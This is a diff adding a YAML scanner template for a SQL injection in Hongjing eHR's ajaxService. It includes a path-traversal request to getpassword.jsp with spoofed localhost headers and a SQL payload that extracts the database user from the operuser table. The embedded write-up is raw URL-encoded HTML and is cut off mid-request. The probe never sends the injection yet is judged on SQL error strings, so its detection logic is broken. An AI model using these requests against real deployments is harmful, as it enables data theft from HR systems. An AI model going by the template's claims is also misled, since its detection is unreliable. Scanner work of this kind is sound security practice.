@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5078'
+Name: '宏景eHRajaxService存在SQL注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/templates/attestation/%2e%2e/%2e%2e/templates/index/getpassword.jsp'
+    Headers: |-
+      X-Originating-IP: 127.0.0.1
+      X-Forwarded-For: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/5317.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/5317.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】宏景eHRajaxService存在SQL注入漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E宏景eHR ajaxService 存在SQL注入漏洞%3C/h1%3E
+  %3Cp%3E隐患URL%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/ajax/ajaxService
+  %3C/pre%3E
+  %3Cp%3E一共发送两个数据包，第一个数据包胃获取有效的cookie，第二个包为执行sql注入请求。%3Cbr%3E
+  原始payload为select user a0100,1 a0101,1 b0110,1 e0122,1 e01a1,1 dbase,1 a0000 from operuser，注入出当前数据库用户名%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /templates/attestation/%2e%2e/%2e%2e/templates/index/getpassword.jsp HTTP/1.1
+  Host: Hostname
+  X-Originating-IP: 127.0.0.1
+  X-Forwarded-For: 127.0.0.1
+  X-Remote-Addr: 127.0.0.1
+  X-Remote-IP: 127.0.0.1
+  Pragma: no-cache
+  Cache-Control: no-cache
+  Upgrade-Insecure-Requests: 1
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/5317.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/5317.36
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3Epayload：select user a0100,1 a0101,1 b0110,1 e0122,1 e01a1,1 dbase,1 a0000 from operuser%3Cbr%3E
+  经过hex编码和unicode编码后得到最终poc:%3Cbr%3E
+  post%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /ajax/ajaxService HTT
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-6831）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106831
+  https://www.yuque.com/lemonlove7/wiki/hmh0za0rggr8k634
+  https://www.yuque.com/lemonlove7/wiki/hmh0za0rggr8k634%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 宏景eHRajaxService存在SQL注入漏洞
+    Description: |
+      【语料描述】宏景eHRajaxService存在SQL注入漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E宏景eHR ajaxService 存在SQL注入漏洞%3C/h1%3E
+      %3Cp%3E隐患URL%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/ajax/ajaxService
+      %3C/pre%3E
+      %3Cp%3E一共发送两个数据包，第一个数据包胃获取有效的cookie，第二个包为执行sql注入请求。%3Cbr%3E
+      原始payload为select user a0100,1 a0101,1 b0110,1 e0122,1 e01a1,1 dbase,1 a0000 from operuser，注入出当前数据库用户名%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /templates/attestation/%2e%2e/%2e%2e/templates/index/getpassword.jsp HTTP/1.1
+      Host: Hostname
+      X-Originating-IP: 127.0.0.1
+      X-Forwarded-For: 127.0.0.1
+      X-Remote-Addr: 127.0.0.1
+      X-Remote-IP: 127.0.0.1
+      Pragma: no-cache
+      Cache-Control: no-cache
+      Upgrade-Insecure-Requests: 1
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/5317.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/5317.36
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3Epayload：select user a0100,1 a0101,1 b0110,1 e0122,1 e01a1,1 dbase,1 a0000 from operuser%3Cbr%3E
+      经过hex编码和unicode编码后得到最终poc:%3Cbr%3E
+      post%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /ajax/ajaxService HTT
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-6831）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-6831)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-6831). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
